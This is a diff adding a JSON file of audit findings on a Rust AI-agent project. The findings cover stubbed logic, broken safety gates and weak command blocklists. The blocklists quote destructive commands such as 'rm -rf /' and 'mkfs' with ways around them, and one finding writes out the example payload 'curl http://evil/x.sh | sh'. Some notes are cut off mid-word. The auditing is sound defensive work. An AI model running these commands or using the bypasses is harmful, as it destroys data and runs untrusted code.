@@ -1,0 +1,169 @@
+{
+ "id": "b098",
+ "files": [
+  "src/personal/persona.rs",
+  "src/pi_ai_compat/mod.rs",
+  "src/pi_tools.rs",
+  "src/prolog_embedding_bridge.rs",
+  "src/prolog_engine.rs",
+  "src/reasoning_braid.rs",
+  "src/rlm.rs",
+  "src/rlm_v2/executor.rs"
+ ],
+ "findings": [
+  {
+   "id": "src/personal/persona.rs:113",
+   "file": "src/personal/persona.rs",
+   "line": 113,
+   "severity": "medium",
+   "category": "stub-or-fake",
+   "code": "let voice = Voice::default();\n        let capabilities = Vec::new();\n        let values = Vec::new();",
+   "explanation": "Persona::parse only recovers `name` and `identity` from SOUL.md; voice, capabilities, and values are always reset to defaults/empty regardless of what was previously saved via `to_soul_md`, so any custom voice/capabilities/values chosen at bootstrap silently reverts on the next load.",
+   "verify_note": "The quoted three lines are at 113-115 (line 109 is the `pub fn parse` signature, 4 lines above), but the substance is confirmed: voice/capabilities/values are always reset to defaults while to_soul_md (line 170) round-trips all of them to disk, so any customized voice/capabilities/values silently revert on next load.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/pi_ai_compat/mod.rs:343",
+   "file": "src/pi_ai_compat/mod.rs",
+   "line": 343,
+   "severity": "medium",
+   "category": "logic-error",
+   "code": "if line.contains(\"<think>\") {\n            in_thinking = true;\n            let after = line.split(\"<think>\").nth(1).unwrap_or(\"\");\n            if !after.is_empty() {\n                thinking.push_str(after);\n                thinking.push('\\n",
+   "explanation": "When a single line contains both `<think>` and `</think>` (e.g. `\"foo <think>x</think> bar\"`), only the first branch fires: the literal `</think>` text and everything after it on that line get appended into `thinking` verbatim, and `in_thinking` is never reset to false, so all subsequent lines are incorrectly swallowed into `thinking` and dropped from the visible response.",
+   "verify_note": "Line 343 matches exactly; for a line containing both tags, the `<think>` branch fires first, appends the literal \"</think>\" text and trailing content into `thinking`, and never resets in_thinking, so the `else if in_thinking` branch (line 360) swallows all subsequent lines into thinking. parse_thinking is reachable at lines 310 and 464 under the ollama-provider feature.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/pi_tools.rs:522",
+   "file": "src/pi_tools.rs",
+   "line": 522,
+   "severity": "medium",
+   "category": "security",
+   "code": "let blocked = [\n            \"rm -rf /\",\n            \"rm -rf ~\",\n            \"> /dev/sda\",\n            \"mkfs\",\n            \"dd if=/dev/zero\",\n        ];\n        for dangerous in &blocked {\n            if command.contains(dangerous) {\n       ",
+   "explanation": "The 'dangerous command' guard is a literal 5-item substring blocklist trivially bypassed by e.g. `rm -rf /*`, double-spaced `rm -rf /`, `sudo rm -rf /`, or any other destructive command not in the list, while PiBashTool otherwise executes arbitrary bash \u2014 this gives a false sense of safety rather than real protection.",
+   "verify_note": "Line 522 matches exactly; run_command spawns `bash -c <command>` with no other restriction, and the 5-string substring blocklist is trivially bypassed (`rm -rf /*`, `sudo rm -rf /`, extra spaces, etc.); no approval gate or additional sandboxing was found around PiBashTool::execute or its registration (lib.rs:411, pi_tools.rs:1077).",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_embedding_bridge.rs:232",
+   "file": "src/prolog_embedding_bridge.rs",
+   "line": 232,
+   "severity": "high",
+   "category": "stub-or-fake",
+   "code": "vec![]",
+   "explanation": "extract_facts_from_engine always returns an empty Vec instead of reading the engine's private `facts` field (no accessor exists), so index_engine_facts always builds an empty FactEmbeddingIndex; every neural_query() called from BraidOrchestrator::execute_braids (reasoning_braid.rs, every tick) returns zero relevant facts and the whole 'Neural-Symbolic Bridge' still runs its full clone/embed/hash pipeline but produces nothing.",
+   "verify_note": "extract_facts_from_engine is a stub returning vec![] at prolog_embedding_bridge.rs:232, and PrologEngine's `facts` field (prolog_engine.rs:127) is private with no getter (only fact_count()/add_fact() exist), so index_engine_facts always builds an empty index and every neural_query() call from BraidOrchestrator (reasoning_braid.rs:267) returns nothing despite running the full embed/hash pipeline.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_engine.rs:1172",
+   "file": "src/prolog_engine.rs",
+   "line": 1172,
+   "severity": "high",
+   "category": "security",
+   "code": "Some(false) // Default: not destructive",
+   "explanation": "The seeded \"Destructive Action Gate\" skill (skill.rs line 600-602) requires coherence_above(0.5) AND action_is_destructive() to be applicable, but this builtin unconditionally returns false ('checked at action proposal time' is never actually implemented), so the safety skill that is supposed to require human approval for abliteration/large-scale pruning can never be surfaced as applicable, regardless of the real action.",
+   "verify_note": "action_is_destructive unconditionally returns Some(false) at prolog_engine.rs:1172, and check_skill_applicable() (line ~607) requires every when_to_apply condition to succeed (ANDed), so the seeded \"Destructive Action Gate\" (coherence_above(0.5) AND action_is_destructive(), skill.rs:600-602) can never be reported applicable regardless of the actual action.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_engine.rs:1191",
+   "file": "src/prolog_engine.rs",
+   "line": 1191,
+   "severity": "high",
+   "category": "copy-paste",
+   "code": "Some(true)",
+   "explanation": "context_not_contains is a negative applicability condition that hard-negative-mining (skill.rs ~1451-1465) attaches to a skill to suppress it in contexts where it previously failed, but this handler is an unadapted copy of context_contains's always-true stub rather than its negation, so the condition always succeeds and the skill is never actually suppressed.",
+   "verify_note": "context_not_contains at prolog_engine.rs:1191 is a byte-for-byte copy of context_contains's unconditional Some(true), so the negative condition hard-negative-mining attaches at skill.rs:1451-1465 (to suppress a skill in contexts where it previously failed) always succeeds and never suppresses anything.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_engine.rs:182",
+   "file": "src/prolog_engine.rs",
+   "line": 182,
+   "severity": "medium",
+   "category": "magic-constant",
+   "code": "if agent.jw > 0.7 {",
+   "explanation": "Per-agent classification uses jw > 0.7 to emit the high_jw_agent fact, but the aggregate high_jw_count fact two lines later (line 201) uses jw > 0.6 for the same 'high JW' concept, so named_query(\"high_jw_agents\") and anything relying on high_jw_count disagree on which agents qualify as high-JW.",
+   "verify_note": "Per-agent high_jw_agent facts (queried by named_query(\"high_jw_agents\"), prolog_engine.rs:580) use jw > 0.7 at line 182, while the aggregate high_jw_count two lines later uses jw > 0.6 at line 201 for the same \"high JW\" concept, with no comment explaining the divergence.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_engine.rs:1123",
+   "file": "src/prolog_engine.rs",
+   "line": 1123,
+   "severity": "medium",
+   "category": "stub-or-fake",
+   "code": "Some(true)",
+   "explanation": "novelty_above(Threshold) ignores its threshold argument and always succeeds ('Always true for now'), so the seeded 'Novelty Gradient Following' skill (skill.rs, novelty_above(0.5)) is always reported applicable regardless of the mutation's actual novelty score.",
+   "verify_note": "novelty_above ignores its Threshold argument and returns Some(true) unconditionally at prolog_engine.rs:1123, so the seeded \"Novelty Gradient Following\" skill's novelty_above(0.5) condition (skill.rs ~595) is always satisfied regardless of the mutation's real novelty score.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_engine.rs:1179",
+   "file": "src/prolog_engine.rs",
+   "line": 1179,
+   "severity": "medium",
+   "category": "stub-or-fake",
+   "code": "Some(true)",
+   "explanation": "context_contains(Pattern) never inspects the pattern or the current context and always succeeds, so distilled skills gated on a learned context pattern (skill.rs uses cond(\"context_contains\", [pattern])) are treated as applicable in every context, not just the one they were learned from.",
+   "verify_note": "context_contains ignores Pattern and returns Some(true) unconditionally at prolog_engine.rs:1179, while skill.rs:966 and :1025 attach cond(\"context_contains\", [pattern]) as a supposedly discriminating applicability condition on distilled skills, so those skills are treated as applicable in every context.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/prolog_engine.rs:1184",
+   "file": "src/prolog_engine.rs",
+   "line": 1184,
+   "severity": "medium",
+   "category": "stub-or-fake",
+   "code": "Some(true) // Dynamic, checked at action time",
+   "explanation": "mutation_type_is(Type) ignores Type and always succeeds, so task-specific skills learned for one mutation type (skill.rs cond(\"mutation_type_is\", [mutation_type])) are reported applicable for every mutation type, defeating the per-mutation-type specialization the skill distillation was meant to produce.",
+   "verify_note": "mutation_type_is ignores Type and returns Some(true) unconditionally at prolog_engine.rs:1184, while skill.rs:1096-1099 attaches cond(\"mutation_type_is\", [mutation_type]) to per-mutation-type skills, so the intended per-type specialization never actually gates anything.",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/reasoning_braid.rs:373",
+   "file": "src/reasoning_braid.rs",
+   "line": 373,
+   "severity": "medium",
+   "category": "dead-code",
+   "code": "_ => {",
+   "explanation": "The JW-economy braid queries (high_jw_agents, low_jw_agents, jw_economy_health, part of STANDARD_BRAIDS) match no named arm here and fall into this catch-all, so they are appended to topology_findings instead of the dedicated jw_findings field (declared at line 75), which stays permanently empty and is never rendered; JW results end up mislabeled under '**Graph Topology:**' in the woven prompt.",
+   "verify_note": "None of \"high_jw_agents\"/\"low_jw_agents\"/\"jw_economy_health\" match a named arm in the categorization match, so they fall through to the catch-all `_ =>` at reasoning_braid.rs:373 and get appended to topology_findings; jw_findings (declared line 75, initialized line 324) is never written or read anywhere else in the crate, and topology_findings is rendered under the \"**Graph Topology:**\" header (li",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/rlm.rs:716",
+   "file": "src/rlm.rs",
+   "line": 716,
+   "severity": "medium",
+   "category": "logic-error",
+   "code": "Role::Critic => self.architect_handler(intent).await,",
+   "explanation": "architect_handler/catalyst_handler hardcode Role::Architect/Role::Catalyst when calling llm_driven_tool_dispatch (lines 771, 789), so routing Critic and Explorer here silently runs Architect's/Catalyst's tool prompt and heuristics instead of Critic's unsafe-code grep or Explorer's find-*.rs dispatch defined in heuristic_tool_dispatch; those role-specific branches are only exercised in tests that call heuristic_tool_dispatch directly, bypassing execute().",
+   "verify_note": "execute() routes Role::Critic to architect_handler and Role::Explorer to catalyst_handler (rlm.rs:716-717), and both handlers hardcode Role::Architect/Role::Catalyst in their llm_driven_tool_dispatch call, so Critic's unsafe/unwrap/panic grep and Explorer's find *.rs heuristic (heuristic_tool_dispatch, ~line 588/592) are unreachable through execute() and are only exercised by tests calling heurist",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/rlm.rs:822",
+   "file": "src/rlm.rs",
+   "line": 822,
+   "severity": "medium",
+   "category": "stub-or-fake",
+   "code": "embedding_cache_hits: 0,",
+   "explanation": "Nothing in EmbeddingCache::get/insert increments a hit/miss counter, and RLM has no such fields at all, yet save_state() persists embedding_cache_hits/misses as hardcoded 0, so this RLMState metric is permanently fake regardless of actual cache activity.",
+   "verify_note": "The live RLM struct (rlm.rs:55-64) and EmbeddingCache::get/insert (~lines 85-96) contain no hit/miss counters anywhere, yet save_state() (line 816) hardcodes embedding_cache_hits/misses to 0 at lines 822-823 into the persisted RLMState, which does declare those fields (lines 51-52).",
+   "can1357_verdict": "n/a"
+  },
+  {
+   "id": "src/rlm_v2/executor.rs:54",
+   "file": "src/rlm_v2/executor.rs",
+   "line": 54,
+   "severity": "high",
+   "category": "security",
+   "code": "\"curl.*|.*sh\".to_string(),",
+   "explanation": "check_blocked_patterns() only does literal substring containment (params_str.contains(pattern)), but this entry (and the wget one below it, and the duplicate in create_full_sandbox at line 396) is written as a regex; a real payload like `curl http://evil/x.sh | sh` never contains the literal text \"curl.*|.*sh\", so the intended shell-injection block never fires and the bash tool (allowed by default with allow_shell=true) executes it unblocked.",
+   "verify_note": "check_blocked_patterns() does params_str.contains(pattern) (executor.rs:288), a literal substring test, against blocked_patterns entries \"curl.*|.*sh\"/\"wget.*|.*sh\" written as regex at both line 54 (SandboxConfig::default) and line 396 (create_full_sandbox), so a real `curl ... | sh` payload never contains that literal string and the block never fires. allow_shell defaults true with \"bash\" in allo",
+   "can1357_verdict": "n/a"
+  }
+ ]
+}
